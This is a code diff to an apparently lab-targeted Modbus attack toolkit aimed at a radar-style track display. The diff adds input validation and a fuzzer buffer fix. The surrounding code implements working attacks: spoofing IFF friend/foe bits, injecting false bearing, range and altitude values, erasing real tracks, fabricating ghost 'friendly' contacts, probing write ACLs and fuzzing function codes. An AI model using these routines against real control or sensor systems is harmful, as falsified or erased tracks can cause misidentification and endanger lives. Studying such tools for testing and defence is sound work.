@@ -43,7 +43,7 @@ void usage(const char *prog) {
         "  fuzz <iterations>              Send malformed/edge-case function code requests\n"
         "  probe-acl                      Map out an access-control gateway's write\n"
         "                                 policy by testing a range of addresses\n"
-        "  (replay mode: planned, see README roadmap — not yet implemented)\n"
+        "  (replay mode: planned, see README roadmap - not yet implemented)\n"
         "\nExample:\n"
         "  %s 127.0.0.1 15020 enumerate\n"
         "  %s 127.0.0.1 15021 probe-acl\n"
@@ -99,6 +99,10 @@ modbus_t *connect_target(const char *host, int port, const char *bind_ip) {
     return ctx;
 }
 
+bool valid_track(int track) {
+    return track >= 0 && track <= 3;
+}
+
 int mode_enumerate(modbus_t *ctx) {
     uint8_t coils[32] = {0};
     uint16_t hregs[128] = {0};
@@ -136,6 +140,7 @@ int mode_enumerate(modbus_t *ctx) {
 }
 
 int mode_spoof_iff(modbus_t *ctx, int track, int friend_bit) {
+    if (!valid_track(track)) { fprintf(stderr, "[-] track must be 0-3\n"); return 1; }
     int coil_addr = 8 + track;
     printf("[*] Writing coil[%d] (IFF_TRACK%d_FRIEND) = %d\n", coil_addr, track + 1, friend_bit);
     if (modbus_write_bit(ctx, coil_addr, friend_bit) == -1) {
@@ -148,6 +153,7 @@ int mode_spoof_iff(modbus_t *ctx, int track, int friend_bit) {
 }
 
 int mode_spoof_track(modbus_t *ctx, int track, int bearing, int range10, int alt10, int speed) {
+    if (!valid_track(track)) { fprintf(stderr, "[-] track must be 0-3\n"); return 1; }
     int base = track * 4;
     uint16_t vals[4] = {
         static_cast<uint16_t>(bearing),
@@ -161,21 +167,23 @@ int mode_spoof_track(modbus_t *ctx, int track, int bearing, int range10, int alt
         fprintf(stderr, "[-] write_registers failed: %s\n", modbus_strerror(errno));
         return 1;
     }
-    printf("[+] False kinematic data injected — no bounds checking or auth on the write.\n");
+    printf("[+] False kinematic data injected - no bounds checking or auth on the write.\n");
     return 0;
 }
 
 int mode_kill_track(modbus_t *ctx, int track) {
+    if (!valid_track(track)) { fprintf(stderr, "[-] track must be 0-3\n"); return 1; }
     printf("[*] Clearing coil[%d] (TRACK%d_ACTIVE)\n", track, track + 1);
     if (modbus_write_bit(ctx, track, 0) == -1) {
         fprintf(stderr, "[-] write_bit failed: %s\n", modbus_strerror(errno));
         return 1;
     }
-    printf("[+] Track %d marked inactive — a real track can be erased from the display this way.\n", track + 1);
+    printf("[+] Track %d marked inactive - a real track can be erased from the display this way.\n", track + 1);
     return 0;
 }
 
 int mode_ghost_track(modbus_t *ctx, int track) {
+    if (!valid_track(track)) { fprintf(stderr, "[-] track must be 0-3\n"); return 1; }
     printf("[*] Fabricating track %d with no sensor basis: active + friendly\n", track + 1);
     if (modbus_write_bit(ctx, track, 1) == -1 ||
         modbus_write_bit(ctx, 8 + track, 1) == -1) {
@@ -184,20 +192,20 @@ int mode_ghost_track(modbus_t *ctx, int track) {
     }
     uint16_t vals[4] = {90, 50, 200, 150};
     modbus_write_registers(ctx, track * 4, 4, vals);
-    printf("[+] Ghost track injected — a nonexistent contact now shows as active+friendly.\n");
+    printf("[+] Ghost track injected - a nonexistent contact now shows as active+friendly.\n");
     return 0;
 }
 
 const char *classify_write_result(int rc) {
     if (rc != -1) return "ALLOWED";
-    if (errno == EMBXILFUN) return "DENIED (illegal function — likely untrusted source IP)";
-    if (errno == EMBXILADD) return "DENIED (illegal data address — out of the writable range)";
+    if (errno == EMBXILFUN) return "DENIED (illegal function - likely untrusted source IP)";
+    if (errno == EMBXILADD) return "DENIED (illegal data address - out of the writable range)";
     return "DENIED (other error)";
 }
 
 int mode_probe_acl(modbus_t *ctx) {
     printf("[*] Probing write access across a spread of coils/registers.\n");
-    printf("[*] This does not bypass an access-control gateway — it maps out\n");
+    printf("[*] This does not bypass an access-control gateway - it maps out\n");
     printf("    which addresses/functions this connection is allowed to touch.\n\n");
 
     struct Probe { const char *label; bool is_coil; int addr; };
@@ -230,6 +238,12 @@ int mode_fuzz(modbus_t *ctx, int iterations) {
     printf("[*] Sending %d malformed/edge-case function-code requests...\n", iterations);
     int errors = 0, unexpected_ok = 0;
 
+    // Destination buffers sized to libmodbus's maximum read quantities, so
+    // a read that unexpectedly succeeds writes into real storage rather than
+    // a null pointer (which would crash the toolkit, not the target).
+    uint8_t  bitbuf[2000];   // MODBUS_MAX_READ_BITS
+    uint16_t regbuf[125];    // MODBUS_MAX_READ_REGISTERS
+
     for (int i = 0; i < iterations; i++) {
         int addr = rand() % 300 - 100;       // includes out-of-range and negative
         int qty  = (rand() % 300) - 50;      // includes zero, negative, oversized
@@ -237,8 +251,8 @@ int mode_fuzz(modbus_t *ctx, int iterations) {
         int rc;
         int op = i % 4;
         switch (op) {
-            case 0: rc = modbus_read_bits(ctx, addr, qty, nullptr); break;
-            case 1: rc = modbus_read_registers(ctx, addr, qty, nullptr); break;
+            case 0: rc = modbus_read_bits(ctx, addr, qty, bitbuf); break;
+            case 1: rc = modbus_read_registers(ctx, addr, qty, regbuf); break;
             case 2: {
                 uint16_t v = static_cast<uint16_t>(rand());
                 rc = modbus_write_register(ctx, addr, v);
@@ -259,7 +273,7 @@ int mode_fuzz(modbus_t *ctx, int iterations) {
 
     printf("[*] Fuzz summary: %d rejected as expected, %d unexpected successes\n", errors, unexpected_ok);
     if (unexpected_ok > 0) {
-        printf("[!] Unexpected successes indicate missing bounds validation on the target — investigate.\n");
+        printf("[!] Unexpected successes indicate missing bounds validation on the target - investigate.\n");
     }
     return 0;
 }
